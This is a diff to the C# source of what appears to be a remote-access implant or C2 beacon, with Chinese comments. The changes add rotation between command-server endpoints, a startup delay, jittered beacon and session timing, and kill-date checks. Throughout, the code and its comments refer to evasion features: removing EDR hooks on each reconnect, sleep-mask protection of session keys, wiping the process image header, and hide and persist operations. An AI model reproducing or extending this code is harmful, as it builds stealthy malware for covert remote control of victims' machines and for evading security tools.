@@ -114,6 +114,7 @@ namespace Yj
         {
             // Executor 的 sleep 命令需要回写本实例的间隔字段
             Ex.Owner = this;
+            InitRuntime();
         }
 
         // internal 而非 private：Executor.AutoReside 要用它记录自动驻留的结果，
@@ -140,11 +141,10 @@ namespace Yj
 
         static readonly object _logLock = new object();
 
-        Transport MakeTransport()
+        Transport MakeTransport(Endpoint ep)
         {
-            string t = Cfg.Transport_;
-            if (t == "http" || t == "https") return new HttpTransport();
-            return new TcpTransport();
+            if (ep.Transport == "http" || ep.Transport == "https") return new HttpTransport(ep);
+            return new TcpTransport(ep);
         }
 
         Dictionary<string, object> RegisterBody()
@@ -166,14 +166,23 @@ namespace Yj
             // 重启过，内存里的会话是新建的、host_uid 为空。载荷在注册包里
             // 再报一次，服务端就能补齐，重启前后会话 id 派生规则才一致。
             d["host_uid"] = Util.HostUidHex();
+            Dictionary<string, object> extra = RegisterExtras();
+            foreach (KeyValuePair<string, object> kv in extra) d[kv.Key] = kv.Value;
             return d;
         }
 
         public void Run()
         {
-            if (Cfg.KillDate.Length > 0 &&
-                DateTime.Now.ToString("yyyy-MM-dd").CompareTo(Cfg.KillDate) > 0)
-                return;
+            if (IsExpired()) return;
+
+            // F3 启动随机延迟：在首次对外动作之前可中断地等待。
+            double startup = CurrentRhythm.StartupDelay();
+            if (startup > 0)
+            {
+                Log("startup delay: " + startup.ToString("0.###") + "s");
+                WaitRuntime(startup);
+                if (!Running || IsExpired()) return;
+            }
 
             // 先把自身路径钉死：ADump() 会清零镜像头，之后
             // Process.MainModule 就再也读不到路径，hide / persist /
@@ -226,19 +235,48 @@ namespace Yj
             // 所以它必须排在这一行之前。
             Ex.AutoOps();
 
+            string retryId = null;
             while (Running)
             {
+                if (IsExpired()) { Running = false; break; }
+                EndpointSlot slot = null;
+                if (retryId != null)
+                {
+                    slot = EpPool.Find(retryId);
+                    retryId = null;
+                }
+                if (slot == null) slot = EpPool.Select();
+                if (slot == null)
+                {
+                    // 全部端点都在冷却：睡到最早解冻时刻（带 0–20% 抖动）。
+                    double wait = EpPool.WaitSeconds();
+                    double jitter = 1.0;
+                    lock (_jitterRng) jitter += _jitterRng.NextDouble() * 0.2;
+                    SetLastDelay(wait * jitter);
+                    Log("endpoints: all cooling, wait " + (wait * jitter).ToString("0.0") + "s");
+                    WaitRuntime(wait * jitter);
+                    continue;
+                }
+                ForceReconnect = false;
+                Endpoint ep = slot.Cfg.Clone();
+                _curEndpoint = ep;
+                string epId = ep.Id;
                 bool linked = false;
                 try
                 {
                     // 重连前先注销上一条传输的密钥登记，避免 _sec 只增不删。
                     // 必须在 Tr 被替换之前做，Xd 按引用比对，换掉之后就找不到了。
                     try { EvasionDeep.Xd(OldKeys); } catch (Exception) { }
-                    Tr = MakeTransport();
+                    Tr = MakeTransport(ep);
+                    TcpTransport tcpTr = Tr as TcpTransport;
+                    if (tcpTr != null)
+                        tcpTr.SetReadTimeoutSeconds(ReadTimeoutSeconds(CurrentRhythm.MaxDelayBoundSeconds()));
                     Tr.Connect();
                     linked = true;
                     FailStreak = 0;
-                    Log("connected via " + Tr.Name);
+                    EpPool.Success(epId);
+                    Log("connected via " + Tr.Name + " endpoint=" + epId +
+                        " (" + ep.Host + ":" + ep.Port + ")");
                     // 连接建立后把会话密钥登记进 sleep mask 保护范围
                     try { OldKeys = EvasionDeep.Xp(Tr); } catch (Exception) { }
                     // 每次重连都重新剥 hook，EDR 可能在断线期间重新注入。
@@ -260,7 +298,7 @@ namespace Yj
                         Log("ntpatch: " + pn);
                     }
                     catch (Exception ex) { Log("ntpatch 抛出: " + ex.GetType().Name); }
-                    if (Cfg.Mode == "session" && Tr is TcpTransport)
+                    if (ep.Mode == "session" && Tr is TcpTransport)
                         SessionLoop();
                     else
                         BeaconLoop();
@@ -272,12 +310,34 @@ namespace Yj
                 finally
                 {
                     try { if (Tr != null) Tr.Close(); } catch (Exception) { }
-                    // 一次连接的生命周期结束。真正连上过就说明网络是通的，
-                    // 退避从 1 倍起算；连都没连上（DNS/端口/RST）则累加退避，
-                    // 避免服务端长期不可达时把本机网络打得全是重连噪音。
-                    if (!linked) FailStreak++;
+                    bool forced = ForceReconnect;
+                    if (linked)
+                    {
+                        // 正常断线：先记一次失败，按旧退避重试同一端点一次；
+                        // 重试连不上（Failure 累加到 2）就切下一个端点。
+                        if (Running && !forced && !IsExpired())
+                        {
+                            int fc = EpPool.Failure(epId);
+                            if (fc <= 1)
+                            {
+                                Backoff();
+                                if (Running && !ForceReconnect && !IsExpired()) retryId = epId;
+                            }
+                            else
+                            {
+                                ShortJitterWait();
+                            }
+                        }
+                    }
+                    else if (!forced && Running)
+                    {
+                        int fc = EpPool.Failure(epId);
+                        Log("endpoint failed: " + epId + " (fail=" + fc + ")");
+                        // 连不上时只做 0.5–2s 短抖动静默切下一个；全部冷却由
+                        // 循环顶部的 WaitSeconds 统一等待，不会打满 CPU/网络。
+                        ShortJitterWait();
+                    }
                 }
-                Backoff();
             }
         }
 
@@ -294,7 +354,7 @@ namespace Yj
             int cap = Math.Min(b * 10, 300);
             int wait = Math.Min(b * (1 << Math.Min(FailStreak, 4)), cap);
             var r = new Random();
-            double j = r.NextDouble() * (Math.Max(0, Math.Min(99, Jitter)) / 100.0);
+            double j = r.NextDouble() * (Math.Max(0, Math.Min(90, Jitter)) / 100.0);
             int ms = (int)(wait * (1 + j) * 1000);
             Log("backoff: " + (ms / 1000) + "s (fail=" + FailStreak + ")");
             // 用 WaitOne 而不是 Thread.Sleep：kill 能让它立刻醒。
@@ -358,7 +418,10 @@ namespace Yj
                     // 这也顺带修掉了「休眠 4 小时 → TickCount 只走几秒 →
                     // 看门狗认为正常 → 死连接永远不断」那个不上线的根因。
                     double idle = IdleSeconds();
-                    double limit = (Math.Max(1, Sleep) * 3 + 60);
+                    // 判活阈值覆盖最近一次节律延迟（含空闲退避/非活跃时段），
+                    // 不再用固定 Sleep*3+60 误杀合法长睡。
+                    double eff = Math.Max(1.0, Math.Max((double)Sleep, GetLastDelay()));
+                    double limit = (eff * 3 + 60);
                     if (idle > limit)
                     {
                         if (myGen != SessionGen) break;   // 判死前最后确认一次
@@ -373,20 +436,28 @@ namespace Yj
             beat.IsBackground = true;
             beat.Start();
 
-            while (Running && SessionAlive && myGen == SessionGen)
+            while (Running && SessionAlive && myGen == SessionGen && !ForceReconnect)
             {
-                // 用可中断等待替代 Thread.Sleep：CmdSleep 写字段后
-                // SleepGate.Set()，这里立刻醒来按新间隔重算，不必等满旧的
-                // （可能 3600 秒）间隔。
-                // kill 或读线程断连时也能被 Set() 立刻打断。
-                int ms = (int)(Math.Max(1, Sleep) * 1000L);
-                if (ms > 0) SleepGate.WaitOne(ms, false);
+                if (IsExpired()) { Running = false; break; }
+                int idle = SessionIdle();
+                Rhythm r = CurrentRhythm;
+                double delay = r.NextDelay(idle);
+                SetLastDelay(delay);
+                // 读超时跟随节律上限，避免 idle_backoff/非活跃时段的
+                // 长等待被 Stream.Read 的 900s 硬上限误杀。
+                tcp.SetReadTimeoutSeconds(ReadTimeoutSeconds(r.MaxDelayBoundSeconds()));
+                WaitRuntime(delay);
                 if (!Running || !SessionAlive) break;
                 if (myGen != SessionGen) break;
+                if (ForceReconnect) break;
+                if (IsExpired()) { Running = false; break; }
                 try
                 {
+                    double next = CurrentRhythm.NextDelay(GetIdle());
+                    SetLastDelay(next);
                     var b = new Dictionary<string, object>();
                     b["ts"] = (long)(DateTime.UtcNow - new DateTime(1970, 1, 1)).TotalSeconds;
+                    b["next"] = Math.Round(next, 3);
                     tcp.SendFrame(Proto.Envelope(Proto.MSG_PING, b, 0));
                     TouchBeat();
                 }
@@ -407,9 +478,21 @@ namespace Yj
 
             while (Running)
             {
-                Thread.Sleep((int)(JitteredSleep() * 1000));
+                if (IsExpired()) { Running = false; return; }
+                if (ForceReconnect) return;
+                int idle = GetIdle();
+                Rhythm r = CurrentRhythm;
+                double delay = r.NextDelay(idle);
+                SetLastDelay(delay);
+                WaitRuntime(delay);
+                if (!Running) return;
+                if (IsExpired()) { Running = false; return; }
+                if (ForceReconnect) return;
+                double next = CurrentRhythm.NextDelay(GetIdle());
+                SetLastDelay(next);
                 var b = new Dictionary<string, object>();
                 b["ts"] = (long)(DateTime.UtcNow - new DateTime(1970, 1, 1)).TotalSeconds;
+                b["next"] = Math.Round(next, 3);
                 List<Dictionary<string, object>> got;
                 try { got = Tr.Roundtrip(Proto.Envelope(Proto.MSG_POLL, b, 0)); }
                 catch (Exception ex)
@@ -419,6 +502,18 @@ namespace Yj
                     SessionAlive = false;
                     return;
                 }
+                bool gotTask = false;
+                foreach (var e in got)
+                {
+                    object tv;
+                    if (e.TryGetValue("t", out tv) && Convert.ToInt32(tv) == Proto.MSG_TASK)
+                    {
+                        gotTask = true;
+                        break;
+                    }
+                }
+                if (gotTask) ResetActivity();
+                else SetIdle(idle + 1);
                 foreach (var e in got) HandleEnv(e);
             }
         }
@@ -427,7 +522,7 @@ namespace Yj
         {
             int b = Math.Max(1, Sleep);
             var r = new Random();
-            return b * (1 + r.NextDouble() * (Math.Max(0, Math.Min(99, Jitter)) / 100.0));
+            return b * (1 + r.NextDouble() * (Math.Max(0, Math.Min(90, Jitter)) / 100.0));
         }
 
         // --------------------------------------------------------- 信封处理 --
